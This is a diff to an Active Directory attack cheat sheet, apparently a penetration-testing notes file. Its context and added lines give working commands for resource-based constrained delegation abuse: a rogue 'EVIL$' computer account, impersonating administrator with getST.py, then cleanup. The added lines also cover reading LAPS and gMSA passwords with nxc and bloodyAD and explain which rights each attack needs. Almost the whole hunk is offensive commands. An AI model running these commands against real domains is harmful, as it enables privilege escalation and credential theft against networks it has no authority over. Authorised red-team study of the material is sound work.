@@ -156,11 +156,16 @@ rbcd.py -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action write -dc-ip DC_IP
 getST.py -spn 'cifs/target.domain.local' -impersonate administrator -dc-ip DC_IP 'domain.local/EVIL$:P@ss123'
 # cleanup
 rbcd.py -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action flush -dc-ip DC_IP domain.local/attacker:pass
-addcomputer.py -computer-name 'EVIL$' -action delete -dc-ip DC_IP domain.local/attacker:pass
-# Read LAPS / gMSA password via AllExtendedRights/GenericAll on a computer
+addcomputer.py -computer-name 'EVIL$' -delete -dc-ip DC_IP domain.local/attacker:pass
+# Read legacy LAPS password via AllExtendedRights/GenericAll on a computer
+# (Windows LAPS stores msLAPS-Password / msLAPS-EncryptedPassword instead; the encrypted one
+#  also needs the principal to be an authorized decryptor)
 nxc ldap DC_IP -u attacker -p pass --laps
 bloodyAD -u attacker -p pass -d domain.local --host DC_IP get object 'TARGET$' --attr ms-Mcs-AdmPwd
-# gMSA managed password (readable with the right)
+# gMSA managed password: needs the ReadGMSAPassword edge, i.e. your principal (or a group it is in)
+# is listed in the gMSA's msDS-GroupMSAMembership. AllExtendedRights alone does not grant this.
+# If you only hold GenericAll/WriteDACL on the gMSA, you must first add yourself to
+# msDS-GroupMSAMembership (a change to restore afterwards).
 nxc ldap DC_IP -u attacker -p pass --gmsa
 ```
 
